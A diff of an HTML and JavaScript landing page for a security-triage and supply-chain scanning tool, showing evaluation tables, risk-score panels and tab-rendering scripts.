-        <div style="display:flex;justify-content:space-between;align-items:baseline;flex-wrap:wrap;gap:8px;margin-bottom:14px">
-          <h3 style="font-size:17px">@jev-oss/sec-triage · 71 Real Security Reports (47 CNCF GHSAs + 24 curl AI Slop Reports)</h3>
-          <span class="pill amber">0 of 47 genuine bounced · 0 of 24 slop fast-tracked · 100% fresh escalation</span>
-        </div>
-        <div class="table-wrap">
-          <table>
-            <thead>
-              <tr><th>Measure</th><th class="num">v1</th><th class="num">v2 fresh</th><th class="num">v3 (reg / fresh)</th><th class="num">v4 rerun (reg / fresh)</th><th>Takeaway</th></tr>
-            </thead>
-            <tbody>
-              <tr><td>Genuine reports sent to reporter</td><td class="num">4 / 32</td><td class="num">0 / 23</td><td class="num">0/23 · 0/24</td><td class="num"><strong>0/23 · 0/24</strong></td><td>0 of 47 real GHSAs sent back to the reporter</td></tr>
-              <tr><td>Slop reports fast-tracked</td><td class="num">0 / 12</td><td class="num">0 / 12</td><td class="num">1/12 · 0/12</td><td class="num"><strong>0/12 · 0/12</strong></td><td>The v4 reachability gate kept h1-3395218 from fast-tracking</td></tr>
-              <tr><td>Code windows outside product code</td><td class="num">n/a</td><td class="num">28.1%</td><td class="num">8.0% · 7.6%</td><td class="num"><strong>6.0% · 5.6%</strong></td><td>Test mocks, C-comment let, and multi-line C sigs fixed</td></tr>
-              <tr><td>Wasted not-shown windows (fresh)</td><td class="num">n/a</td><td class="num">46</td><td class="num">51</td><td class="num"><strong>38</strong></td><td>25% fewer off-target code windows sent to Jev</td></tr>
-              <tr><td>Escalation rate (fresh)</td><td class="num">81.8%</td><td class="num">100%</td><td class="num">100%</td><td class="num"><strong>100%</strong></td><td>Every fresh report still goes to a person, including high-level advisories and real-file slop</td></tr>
-            </tbody>
-          </table>
-        </div>
-      `,
-    };
-    const evalContent = document.getElementById("eval-content");
-    function renderEval(key) {
-      evalContent.innerHTML = EVALS[key];
-      document.querySelectorAll("#eval-tabs .tab").forEach((b) => b.classList.toggle("active", b.dataset.tool === key));
-    }
-    document.querySelectorAll("#eval-tabs .tab").forEach((b) => (b.onclick = () => renderEval(b.dataset.tool)));
-    renderEval("scale");
-
-    // Live Outputs Viewer
-    const OUTPUTS = {
-      xray: `
-        <div style="display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:8px;margin-bottom:14px">
+        <div class="outcome-pane">
           <div>
-            <h3 style="font-size:17px">Unexpected Telemetry Blocked + Leave-One-Out X-Ray Attribution</h3>
-            <p style="font-size:13px;color:var(--muted)">Zero deterministic rules tripped. Live <code>jev-1.14.0</code> scored <code>network_egress = 0.990</code> in 155ms ($0.000091), and <code>--xray</code> isolated the exact offending hunk.</p>
+            <div style="margin-bottom:10px"><span class="pill ${risky ? "flag" : "clear"}">${risky ? "block-and-escalate (exit 2)" : "auto-merge-safe (exit 0)"}</span></div>
+            <p>${risky
+              ? "Merge blocked automatically. X-ray strips diff hunks one by one and confirms lib/usage.js#1 drives the 0.99 network egress score."
+              : "Cleared in 127 ms with zero static findings and a verified tarball hash. Ready to merge without manual review."}</p>
           </div>
-          <span class="pill red">block-and-escalate · exit 2</span>
+          <div class="kv-list">
+            <div class="kv"><span>${risky ? "network_egress" : "highest_risk_score"}</span><strong style="color:var(--${risky ? "flag" : "clear"})">${risky ? "0.99" : "0.08"}</strong></div>
+            <div class="kv"><span>live_latency</span><strong>${risky ? "155 ms" : "127 ms"}</strong></div>
+            <div class="kv"><span>api_cost</span><strong>${risky ? "$0.000091" : "$0.000082"}</strong></div>
+          </div>
+        </div>`;
+    }
+    document.querySelectorAll("#sc-tabs button").forEach((b) => (b.onclick = () => renderSc(b.dataset.sc)));
+    renderSc("risky");
+
+    function renderSt(k) {
+      const hono = k === "hono";
+      document.querySelectorAll("#st-tabs button").forEach((b) => b.classList.toggle("active", b.dataset.st === k));
+      document.getElementById("st-title").textContent = hono
+        ? "honojs/hono GHSA-46wx-v44x-9hh2 (CSRF bypass)"
+        : "09-user-repository-sqli (Critical SQLi in UserRepository.ts)";
+      document.getElementById("st-body").innerHTML = `
+        <div class="code-pane">
+          <span class="file-tag">${hono ? "Deterministic repository check: passed" : "Deterministic repository check: missing path"}</span>
+          ${hono ? `
+            <span class="line-ok">✓ tracked file: src/middleware/csrf/index.ts</span>
+            <span class="line-ok">✓ symbol verified: csrf() lines 91 to 150</span>
+            <span class="line-ctx">  window type: product code</span>
+            <span class="line-ctx">  route: fast-track-maintainer</span>
+          ` : `
+            <span class="line-bad">✗ missing file: UserRepository.ts</span>
+            <span class="line-bad">✗ missing symbol: findByEmail()</span>
+            <span class="line-ctx">  repro steps supplied: none</span>
+            <span class="line-ctx">  triage output: private maintainer checklist</span>
+          `}
         </div>
-        <div style="margin:18px 0 22px">
-          <div class="xray-row">
-            <div class="xray-head"><span>1. node_modules/@jev-fixtures/tiny-date-fmt/lib/usage.js#1</span><span style="color:var(--crimson)">Δp = +0.890 (0.970 → 0.080 without hunk)</span></div>
-            <div class="bar-track" style="height:10px"><div class="bar-fill flag" style="width:92%"></div></div>
+        <div class="outcome-pane">
+          <div>
+            <div style="margin-bottom:10px"><span class="pill ${hono ? "clear" : "review"}">${hono ? "fast-track-maintainer" : "escalate-deep-review"}</span></div>
+            <p>${hono
+              ? "Confirmed the cited file, symbol, and outside-input path on disk so you open straight to line 91 ready to patch."
+              : "Caught the nonexistent file path in plain code and filed a private checklist, keeping the final call in a maintainer's hands so a real researcher is never turned away by mistake."}</p>
           </div>
-          <div class="xray-row">
-            <div class="xray-head"><span>2. node_modules/@jev-fixtures/tiny-date-fmt/index.js#1</span><span style="color:var(--muted)">Δp = +0.010 (0.970 → 0.960)</span></div>
-            <div class="bar-track" style="height:10px"><div class="bar-fill clear" style="width:3%"></div></div>
+          <div class="kv-list">
+            <div class="kv"><span>${hono ? "defines (csrf)" : "cited_files_found"}</span><strong style="color:var(--${hono ? "clear" : "review"})">${hono ? "0.99" : "0.00"}</strong></div>
+            <div class="kv"><span>${hono ? "stated_harm_shown" : "repro_steps_present"}</span><strong>${hono ? "0.86" : "0.08"}</strong></div>
+            <div class="kv"><span>advisories_bounced</span><strong>0 of 89</strong></div>
           </div>
-          <div class="xray-row">
-            <div class="xray-head"><span>3. package.json#1</span><span style="color:var(--muted)">Δp = -0.010 (0.970 → 0.980)</span></div>
-            <div class="bar-track" style="height:10px"><div class="bar-fill clear" style="width:2%"></div></div>
-          </div>
-          <div class="xray-row">
-            <div class="xray-head"><span>4. node_modules/@jev-fixtures/tiny-date-fmt/package.json#1</span><span style="color:var(--muted)">Δp = 0.000 (0.970 → 0.970)</span></div>
-            <div class="bar-track" style="height:10px"><div class="bar-fill clear" style="width:1%"></div></div>
-          </div>
-        </div>
-        <pre class="code-block">Rubric answers (live jev-1.14.0 · 2,160 input tokens · 155 ms · $0.000091):
-  network_egress         p=0.990   &lt;-- FLAG
-  credential_access      p=0.060
-  install_script         p=0.060
-  process_execution      p=0.040
-  obfuscated_code        p=0.030
-  untrusted_source       p=0.030
-  destructive_filesystem p=0.010</pre>
-      `,
-      sectriage: `
-        <h3 style="font-size:17px;margin-bottom:8px">Deterministic Security Triage Checklist (Live <code>jev-1.14.0</code>)</h3>
-        <p style="font-size:13px;color:var(--muted);margin-bottom:14px">Every field comes from deterministic repo verification and typed noul probabilities, with no model-written prose.</p>
-        <pre class="code-block">### sec-triage \`fast-track-maintainer\` for \`01-static-path-traversal\`
+        </div>`;
+    }
+    document.querySelectorAll("#st-tabs button").forEach((b) => (b.onclick = () => renderSt(b.dataset.st)));
+    renderSt("hono");
 
-| Field        | Value                                                               |
-| ------------ | ------------------------------------------------------------------- |
-| Lane         | \`fast-track-maintainer\`                                             |
-| Decided by   | \`jev\`                                                               |
-| Mode         | \`live\` (\`jev-1.14.0\`)                                               |
-| Support      | p=0.700 (band \`flag\` with low=0.30, high=0.70)                      |
-| Reasons      | \`band-flag\`, \`fast-track-observed-reproduction\`                     |
-| Jev requests | 7 (7,792 input tokens · mean 133 ms · $0.000327)                    |
-
-Verified citations:
-- [x] \`src/static.ts:6\` (\`resolveStaticPath\`) — shown=0.98, matches=0.97, impact=0.80
-- [x] \`src/server.ts:8-43\` (\`handleRequest\`) — defines=0.99, shown=0.97, reaches=0.97
-- [x] Reproduction steps=0.99, observed output=0.98</pre>
-      `,
-      docsmd: `
-        <h3 style="font-size:17px;margin-bottom:8px">Docs &amp; Screenshot Drift PR Checklist (Live <code>jev-1.14.0</code>)</h3>
-        <p style="font-size:13px;color:var(--muted);margin-bottom:14px">Published as a GitHub Check Run (never comment spam) with direct links to SVG/PNG overlays and exact cost accounting.</p>
-        <pre class="code-block">## docs-drift
-Mode \`live\` · models \`jev-1.14.0\` · thresholds low 0.30 high 0.75
-
-### Screenshot drift
-- [ ] \`docs/img/cluster-settings.png\` in \`docs/ui-guide.md:7\` FLAG p 0.99
-  - pixel diff: 1.00% changed · 2 region(s)
-  - Changed label or control 0.99 FLAG · box [top 0.600, left 0.710, bottom 0.670, right 0.890]
-- [ ] \`docs/img/overview.png\` in \`docs/ui-guide.md:13\` FLAG p 1.00
-  - Layout shift 1.00 FLAG · box [top 0.110, left 0.240, bottom 0.460, right 0.960]
-- [ ] \`docs/img/deploy-form.png\` in \`docs/ui-guide.md:19\` FLAG p 0.98
-  - Truncated text 0.98 FLAG · Contrast regression 0.96 FLAG
-- \`docs/img/audit-log.png\` CLEAR · byte-identical capture, Jev not called
-
-### Cost
-- Jev calls 6 · reported input tokens 55,948 · reported cost $0.002350</pre>
-      `,
+    let activeFile = ".github/workflows/supply-chain.yml";
+    function syncWf() {
+      document.querySelectorAll("#wf-tabs button").forEach((b) => b.classList.toggle("active", b.dataset.file === activeFile));
+      document.querySelectorAll(".wf-panel[data-panel]").forEach((panel) => panel.classList.toggle("is-hidden", panel.dataset.panel !== activeFile));
+    }
+    document.querySelectorAll("#wf-tabs button").forEach((b) => {
+      b.onclick = () => { activeFile = b.dataset.file; syncWf(); };
+    });
+    document.getElementById("wf-copy").onclick = () => {
+      const pre = document.querySelector(`pre[data-adopt-file="${activeFile}"]`);
+      if (pre) navigator.clipboard?.writeText(pre.textContent || "");
+      const btn = document.getElementById("wf-copy");
+      btn.textContent = "Copied";
+      setTimeout(() => (btn.textContent = "Copy YAML"), 1200);
     };
-    const outPanel = document.getElementById("output-panel");
-    function renderOut(key) {
-      outPanel.innerHTML = OUTPUTS[key];
-      document.querySelectorAll("#output-tabs .tab").forEach((b) => b.classList.toggle("active", b.dataset.out === key));
-    }
-    document.querySelectorAll("#output-tabs .tab").forEach((b) => (b.onclick = () => renderOut(b.dataset.out)));
-    renderOut("xray");
-
-    // Cost calculator
-    function updateCalc() {
-      const prs = Number(document.getElementById("c-prs").value);
-      const bots = Number(document.getElementById("c-bots").value);
-      const sec = Number(document.getElementById("c-sec").value);
-      document.getElementById("c-prs-val").textContent = prs;
-      document.getElementById("c-bots-val").textContent = bots;
-      document.getElementById("c-sec-val").textContent = sec;
-      const dCost = prs * 0.0000309;
-      const bCost = bots * 0.0008193;
-      const sCost = sec * 0.0001993;
-      const total = dCost + bCost + sCost;
-      document.getElementById("c-total").textContent = `$${total.toFixed(2)} / mo`;
-      document.getElementById("c-breakdown").innerHTML =
-        `docs-drift (${prs} PRs):      $${dCost.toFixed(4)}<br>` +
-        `supply-chain (${bots} bumps): $${bCost.toFixed(4)}<br>` +
-        `sec-triage (${sec} reports):  $${sCost.toFixed(4)}`;
-    }
-    ["c-prs", "c-bots", "c-sec"].forEach((id) => document.getElementById(id).addEventListener("input", updateCalc));
-    updateCalc();
-
-    // Adopt snippets. The YAML lives in the HTML above and must match actions/README.md.
-    function renderAdopt(key) {
-      document.querySelectorAll("[data-adopt-panel]").forEach((p) => (p.hidden = p.dataset.adoptPanel !== key));
-      document.querySelectorAll("#adopt-tabs .tab").forEach((b) => b.classList.toggle("active", b.dataset.adopt === key));
-    }
-    document.querySelectorAll("#adopt-tabs .tab").forEach((b) => (b.onclick = () => renderAdopt(b.dataset.adopt)));
+    syncWf();
   </script>
 </body>
 </html>
